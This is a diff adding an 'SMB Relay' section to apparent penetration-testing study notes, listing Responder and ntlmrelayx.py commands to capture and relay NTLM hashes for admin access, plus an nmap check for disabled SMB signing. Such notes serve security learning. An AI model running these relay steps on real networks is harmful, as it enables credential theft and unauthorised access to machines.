@@ -23,6 +23,35 @@ Defend LLMNR Poisoning
   if unable to do this (require Network Access Control, Require strong passwords >14 character in length and be complex)
 
 
+SMB Relay
+  relay hashes to specific machines and potentiallygain access
+    SMB signing must be disabled on the target
+    Relayed user credentials must be admin on machine
+
+  step 1: run responder
+    gedit Responder.conf 
+      set SMB off
+      set HTTP off
+
+  step 2: python Responder.py -I <interface> -rdw
+
+  step 3: set up your relay
+    python ntlmrelayx.py -tf targets.txt -smb2support
+
+  step 4: an event occurs
+    in file explorer search bar put \\KaliIP
+
+  step 5: Win
+
+  have network discovery turned on
+
+  how to check for SMB signing (with nessus or nmap)
+    nmap --script=smb2-security-mode.nse -p445 <networkip/cidr>
+
+
+    
+
+
 
 
 
